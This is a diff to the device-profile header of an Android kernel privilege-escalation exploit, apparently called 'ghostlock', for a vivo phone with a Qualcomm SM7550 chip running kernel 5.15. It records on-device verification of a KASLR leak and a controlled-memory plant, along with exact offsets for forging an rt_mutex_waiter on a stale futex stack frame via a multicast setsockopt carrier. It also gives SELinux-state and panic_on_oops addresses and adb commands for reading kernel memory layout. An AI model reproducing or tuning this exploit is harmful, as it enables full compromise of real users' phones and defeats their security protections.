@@ -16,18 +16,22 @@
 // offsets, the physical placement and the tracefs anchors differ
 // (MediaTek Dimensity 7200 vs Qualcomm SM7550).
 //
-// NOT YET VERIFIED ON DEVICE:
-//   P0_PHYS_OFFSET 0x80000000 / P0_KERNEL_PHYS_LOAD 0x80000000 are the
-//   standard Qualcomm values (DRAM base 0x80000000, boot.img loads the
-//   kernel at the DRAM base; phys delta 0).  Confirm before/after the
-//   first run:
-//     adb shell "cat /proc/iomem | head -40"   -> "System RAM" and "Kernel code"
-//     adb shell cat /sys/kernel/tracing/events/sched/sched_blocked_reason/id
-//     uname -a  (expect 5.15.197-g00fefc828120-dirty)
-//   MM_STRUCT_SZ 0x400 was carried over from the same-family MTK profile
-//   (not re-derived from BTF on this image).  selinux_state.enforcing is
-//   assumed at selinux_state + 0 (the by-far most-referenced field across
-//   194 adrp references).
+// Verified on device (16.2.12.2.W10.V000L1, v0.0.5/v0.0.6 runs):
+//   - P0_PHYS_OFFSET / P0_KERNEL_PHYS_LOAD 0x80000000, phys delta 0
+//   - tracefs event id 110, vfork caller 0x14f810, sched caller 0x2804c4
+//   - KASLR leak + controlled mm + rb_erase plant all land; the fake
+//     waiter shape in the log is exactly the planted geometry
+// Verified offline (Image + BTF + disassembly):
+//   - configfs_buffer / configfs_bin_attribute / rt_mutex_waiter layouts
+//   - configfs_read_iter / configfs_bin_write_iter control flow
+//   - ashmem SET_NAME lands at asa->name + 11 (strscpy prefix prepend)
+//   - MM_STRUCT_SZ 0x400 covers BTF mm_struct size 0x3e0
+//
+// Stack carriers on this kernel:
+//   - sigreturn is UNUSABLE (see SIGRETURN_FPSIMD_WAITER_OFF below)
+//   - MCAST (STACK_WRITER=1) reaches the stale waiter; the build forces it
+//
+// Still unverified on device: pipe physrw stage (never reached yet).
 //
 // Known device deltas vs the iqoo-z9-5g MTK profile:
 //   - no copy_splice_read symbol; COPY_SPLICE_READ = generic_file_splice_read
@@ -174,11 +178,18 @@
 // sock_common_setsockopt(0x40) + ipv6_setsockopt(0x40) +
 // do_ipv6_setsockopt(0x60 + 0x260), with greqs at sp+0x40 = 0x390.
 //
-// Stale waiter: __arm64_sys_futex(0xa0) + do_futex(0x140) +
-// futex_wait_requeue_pi(0x1b0), with tree_entry at sp+0x98 = 0x2f8.
-// Therefore the MCAST stamp starts its fake waiter at 0x390 - 0x2f8 = 0x98.
-#define MCAST_WAITER_OFF 0x98
-// Fake waiter rides the FPSIMD vregs on the SVE restore path.
+// Stale waiter (PD2361, vivo LTO frame layout): __arm64_sys_futex(0xa0) +
+// do_futex(0xd0) + futex_wait_requeue_pi(0x1c0), with tree_entry at
+// sp+0x28 -> A = S - 0x308; the fake waiter spans [S-0x308, S-0x2b0).
+// Therefore the MCAST stamp starts its fake waiter at 0x390 - 0x308 = 0x88.
+#define MCAST_WAITER_OFF 0x88
+// The sigreturn writer cannot reach the stale waiter on this kernel:
+// restore_fpsimd_context's user_fpsimd local sits at depth 0x2c0
+// (__arm64_sys_rt_sigreturn 0x50 + restore_sigframe 0x50 + frame 0x220,
+// local at sp+0x0), which only covers waiter bytes +0x48..0x58, and the
+// sigframe has no SVE record (record 1 is the ESR context, magic
+// 0x45535201), so neither restore path can land the fake waiter at
+// depth 0x308.  Values kept defined but harmless; MCAST is the carrier.
 #define SIGRETURN_FPSIMD_WAITER_OFF 0x08
 #define SIGRETURN_SVE_WAITER_OFF 0x8
 #define SIGRETURN_GROW_SVE 1
@@ -355,6 +366,12 @@
 #define CFG_BIN_BUFFER_OFF 88
 #define CFG_BIN_BUFFER_SIZE_OFF 96
 #define CFG_CB_MAX_SIZE_OFF 100
+
+// Panic diagnostic (opt-in, GHOSTLOCK_PANIC_DEBUG=1 or the marker file
+// /data/local/tmp/ghostlock-panic-debug): panic_on_oops int, verified in
+// kallsyms (D 0xffffffc00ad80c84) and in the Image (initial value 1;
+// panic_timeout = -1, so a panic halts for console/bbkpanic capture).
+#define PANIC_ON_OOPS (KIMAGE_TEXT_BASE + 0x02d80c84ULL)
 
 #define WQ_DFL_PWQ_OFF 0xb0
 #define PWQ_POOL_OFF 0x00
